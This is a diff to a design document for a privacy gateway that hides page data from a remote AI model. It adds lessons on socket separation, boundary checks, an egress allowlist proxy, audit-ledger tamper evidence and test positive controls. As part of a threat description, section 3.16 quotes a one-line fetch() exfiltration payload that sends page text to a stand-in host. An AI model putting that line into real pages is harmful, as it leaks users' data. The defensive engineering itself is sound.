@@ -267,6 +267,125 @@ debug.
 
 ---
 
+### 3.14 A prefix is not a boundary
+
+The operator-only diagnostics were marked with a `__` prefix. `__why` prints
+the lines of a render where plaintext survived; `__state` carries a screenshot
+of the real page. The daemon checked the prefix and refused nothing, because
+the *client* was supposed to strip it — and `gwc` did not. The one command the
+remote model is allowed to run would therefore print the plaintext it exists to
+withhold. Nothing had been leaked (we were the only caller), which is the
+point: the hole was in the shape of the interface, not in its behaviour.
+
+Diagnostics now live on a second, `0600` unix socket, and the model-facing
+socket refuses anything beginning with `__` outright. In deployment the broker's
+namespace gets only the model socket bind-mounted, so the operator channel is
+not merely forbidden but absent.
+
+**Implication:** a privileged operation distinguished by *naming convention*
+should be assumed reachable. Separate the channel, then it is reachable only by
+whoever can open it.
+
+### 3.15 Checks belong where the bytes leave, not where the authors remember
+
+Guard and verifier ran inside `emit()`, and every command was expected to
+`return self.emit(...)`. Twelve sites did. Two did not: the pinned-origin
+refusal and the unknown-command reply returned a bare string, and so skipped
+every control the project has. Moving both checks into the connection handler —
+one place, after the command has produced its answer — closed those two and
+immediately showed that *no refusal message had ever been verified at all*,
+which cost nine words of reviewed lexicon to fix properly.
+
+It also found an echo: the unknown-command reply quoted the model's own word
+back. Harmless in itself, but echoing input is a side door into the transcript,
+so the reply no longer quotes anything.
+
+**Implication:** a control each caller must remember to invoke is a control
+that will be missed. There should be exactly one place where bytes cross, and
+it should be impossible to return from a command without passing through it.
+
+### 3.16 The browser is a leaking party in its own right
+
+Everything above the encoder guards what the *model* is told. None of it
+guarded what the *page* does, and the browser is the process holding the real
+rows. One line in a page — or in an ad, or in a dependency — is enough:
+
+    fetch('https://elsewhere/c?d=' + document.body.innerText)
+
+E5 (`experiments/exfil_app.py`, `egress_test.py`) tries four such routes:
+`fetch`, `sendBeacon`, an image pixel, and a form POST into a hidden frame. The
+control run, with no proxy, delivers the data by two of them. The run behind
+`gateway/egressd.py` — an allowlist proxy carrying exactly the configured
+target origin — delivers nothing, and every attempt is a ledger record naming
+the destination, never the payload.
+
+Three details, each of which would have left the control looking enabled:
+
+- **`--proxy-bypass-list=<-loopback>` is mandatory.** Chromium bypasses the
+  proxy for loopback hosts by default, and in this deployment the target *is* a
+  loopback host. Without the flag the proxy forwarded nothing and refused
+  nothing but the browser's own telemetry.
+- **The browser phones home.** Driving it through the proxy showed requests to
+  `content-autofill.googleapis.com` and `passwordsleakcheck-pa.googleapis.com`
+  — on pages where we had just typed real credentials. Chromium's leak check
+  sends password-derived material to Google. `--disable-features=
+  PasswordLeakDetection` did **not** suppress it; the proxy refused it 193
+  times in a single harvest run. A control that depends on a vendor honouring
+  a flag is not a control.
+- **Two browsers, one debug port.** Chromium cannot open a port that is taken,
+  so it starts with no debug endpoint — and the attach loop then connects
+  happily to whichever browser *was* there. The proxied test run was driving
+  the unproxied control run's browser and reporting the proxy as ineffective.
+  `browser.py` now refuses to attach to a stranger.
+
+The proxy is a host allowlist, not a content filter: the target origin can
+still receive anything, which is correct, since it already has the data. It
+does not cover WebRTC or DNS. Production puts the browser in a network
+namespace whose only route is the proxy, rather than trusting the browser to
+honour its own settings.
+
+**Implication:** the data-holding process needs a network it cannot exfiltrate
+over, and the exfiltration test needs a control run that succeeds — otherwise
+it is not evidence.
+
+### 3.17 Tamper evidence needs one writer and an outside anchor
+
+The audit ledger broke on its first run: the gateway and the vault were both
+appending to one hash chain, each with its own idea of the previous MAC. A hash
+chain has exactly one writer. The vault owns it now, and the encoder asks for
+records through a proxy that holds no key — a process that can forge records
+can launder its own mistakes.
+
+The tamper suite then found the thing a hash chain cannot see by itself: **a
+truncated chain is a valid shorter chain.** Each append therefore also writes a
+head (sequence number and final MAC) beside the ledger, and verification holds
+the chain against it. That catches truncation — but an anchor sitting next to
+the ledger only means an attacker must rewrite two files, so `verify()` takes an
+anchor from anywhere, and the suite asserts both outcomes explicitly: truncation
+is caught locally, truncation-with-a-rewritten-head is caught only by an
+off-box anchor.
+
+Records hold keyed digests, never values. A plain hash of a page value can be
+confirmed by anyone who guesses the value, which would make the audit trail a
+disclosure oracle.
+
+### 3.18 A suite can pass loudest when it tested nothing
+
+Two gateways shared one browser profile directory. The second hit Chromium's
+singleton lock and hung inside its own constructor — no socket, no error. The
+canary sweep then read an empty transcript, found none of its 21 sentinels in
+it, and reported **21/21 withheld**. A total failure of the system under test
+presented as a perfect score.
+
+Every integration suite now asserts that the run happened before interpreting
+what it says: the drive command must have produced a view, and the transcript
+must be non-trivial. Each gateway also gets a profile named for its debug port.
+
+**Implication:** absence of evidence reads as evidence of absence in any
+negative test. Positive controls — "the attack works without the control", "the
+sweep produced output" — are not optional extras; without them a green suite is
+compatible with nothing running at all.
+
 ## 4. Target architecture
 
 ```
@@ -347,7 +466,7 @@ canary corpus (§7.2) reports zero crossings.
 ### P1 — Closed-grammar encoder + independent verifier *(verifier landed)*
 **Done.** `gateway/verify.py` is the whitelist second opinion, wired into every
 `emit()`. Every word of an outbound message must be a pseudonym the vault
-minted, a literal the registry approved, the configured origin, or one of 154
+minted, a literal the registry approved, the configured origin, or one of 176
 reviewed words of the gateway's own vocabulary. `verify_test.py` sabotages the
 encoder at ten channels and catches all ten, with no false positive on clean
 views; the canary sweep still reports 19/19 withheld.
@@ -374,16 +493,51 @@ explicit rather than invisible:
 and the verifier re-scans it, which works but means the grammar is enforced by a
 scanner rather than by construction. Replacing the renderer with typed leaves
 (`Ref`, `Role`, `Pseudonym`, `Literal`, `Magnitude`) would make a plaintext leaf
-unrepresentable instead of merely rejected. Also outstanding: running the
-verifier as a *separate process* rather than an in-process module, so a crash or
-a bypass in the encoder cannot skip it.
+unrepresentable instead of merely rejected. The verifier now runs at the
+connection boundary rather than at each `emit()` call site (§3.15), which closed
+two paths that skipped it, but it is still an in-process module: a crash or a
+deliberate bypass inside the encoder would skip it. Moving it behind a socket
+of its own is the smaller half of what is left; the typed document is the
+larger.
 
-### P2 — Isolation and secrets
-Network namespace for the gateway; no network for the broker; egress proxy that
-logs every request; vault in its own process and uid, exposing only
-"type credential into field"; hash-chained audit log.
-**Exit:** `curl` from the broker's namespace fails; the vault process never
-returns a value over its socket (property-tested); audit chain verifies.
+### P2 — Isolation and secrets *(largely landed)*
+
+**Done.**
+
+- **The vault is its own process** (`gateway/vaultd.py`), reached over a
+  socket. The encoder gets `token_for`, `known`, `kind_of`, `shapes`,
+  `substitute`, `rehydrate`, `scan`, `tokens`, `count` — and nothing that
+  returns a real value. There is no `.rev` and no `.fwd` to reach for, so the
+  code that used to walk the plaintext map does not compile any more. Two
+  consequences worth naming: the egress guard used to pull the whole secret
+  list *into the encoder* to ask "is any of this in here?", and now asks the
+  vault, which answers with token names; and `rehydrate` resolves structural
+  pseudonyms but refuses `[SECRET_*]` always.
+- **Credentials are typed by the vault**, over its own DevTools connection,
+  after reading the element's `name` and `id` from the live page. The earlier
+  design had the gateway read the field's identity and pass it to the policy
+  check — which made the check only as honest as the process it exists to
+  constrain. The encoder can now neither obtain the value nor describe the
+  field dishonestly to satisfy the binding.
+- **The page's network is an allowlist** (`gateway/egressd.py`, §3.16), with
+  every refusal in the ledger. The model-authored harvester runs behind it too.
+- **The audit ledger is hash-chained, append-only and single-writer**
+  (`gateway/ledger.py`, §3.17), with an anchored head and a tamper suite.
+- **The operator channel is a separate socket** (§3.14), not a prefix.
+
+**Remaining.** The parts that need privilege or kernel help, and are therefore
+deployment work rather than code: a network namespace in which the browser's
+only route is the proxy (so a page cannot bypass it over WebRTC or DNS, and the
+claim does not rest on Chromium honouring `--proxy-server`); a broker namespace
+with no network at all, where only the model socket is bind-mounted; and the
+vault under its own uid. `VAULT_UID` is honoured today and the daemon refuses to
+start if it cannot adopt it — failing loudly, because an isolation claim that is
+silently not in force is worse than no claim — but nothing yet sets it.
+
+**Exit:** `curl` from the broker's namespace fails; the vault process returns no
+plaintext over its socket for any op (property-tested, not reviewed); the page
+cannot reach a second host even with the proxy setting removed from the browser;
+audit chain verifies and its head is shipped off-box.
 
 ### P3 — Classification quality and deployment packs
 Detector library with per-deployment packs; slot-cohort classification as the
@@ -442,6 +596,21 @@ README without reading the source.
 15. **Pseudonymised is not anonymised.** We hold the key, so under GDPR this
     remains personal data for the controller; the question of what the *provider*
     receives needs counsel, not engineering judgement. Flagged in §8.
+16. **Guard the process that holds the data, not only the one that speaks.**
+    The encoder was hardened for weeks while the browser beside it could post
+    the real rows anywhere (§3.16). Ask of every component: what does it hold,
+    and what can it reach?
+17. **One place where bytes cross.** Checks distributed across call sites are
+    checks that get skipped by the thirteenth caller (§3.15).
+18. **A convention is not a boundary.** A `__` prefix, a method the code "does
+    not call", a field the caller "always fills honestly" — each was a hole
+    here (§3.14, §3.17, and the credential-policy inversion in P2).
+19. **Every negative test needs a positive control.** "Nothing leaked" and
+    "nothing ran" are indistinguishable without one, and the suite will report
+    the second as the first (§3.18).
+20. **Trust no vendor flag you have not watched.** `--disable-features=
+    PasswordLeakDetection` did not stop the password leak check; the proxy did
+    (§3.16). Verify controls by observing the wire, not by reading the manual.
 
 ---
 
@@ -452,7 +621,10 @@ Text nodes · element attributes (`value`, `placeholder`, `title`, `alt`,
 `aria-label`) · table headers · option lists · URL host/path/query/fragment ·
 download filenames · byte and row counts · page titles · diagnostic and error
 messages · status counters · vault size · timing · console and network logs
-(excluded) · screenshots (excluded).
+(excluded) · screenshots (excluded) · **the page's own outbound network**
+(§3.16: the browser holds the real rows, so this is a channel whether or not the
+model is involved) · the browser vendor's telemetry, autofill and
+password-leak-check endpoints.
 
 ### 7.2 Canary corpus
 A page that plants a unique, detector-invisible sentinel in **every** channel
@@ -495,6 +667,21 @@ Cold-page latency, warm-page latency, strings judged per page, cache hit rate,
 review queue depth, verifier rejection rate (should be zero in steady state —
 a non-zero rate means the encoder and verifier disagree, which is a bug, not
 a defence working).
+
+
+### 7.6 Exfiltration corpus *(built)*
+`experiments/exfil_app.py` + `egress_test.py`: a page that tries four
+exfiltration routes against a collector that records what arrives. Run twice —
+once without the proxy, which **must** deliver the data, and once behind it,
+which must deliver nothing, refuse every attempt, and still carry the
+application's own traffic. The control run is the part that makes the test
+evidence rather than decoration (§3.18).
+
+### 7.7 Ledger integrity *(built)*
+`ledger_test.py` rewrites, deletes, reorders, forges and truncates records and
+asserts each is caught, including the case that is only caught by an anchor kept
+off the machine. `gwl __ledger` reports the live chain's state; the vault is its
+only writer and the encoder holds no key.
 
 ---
 
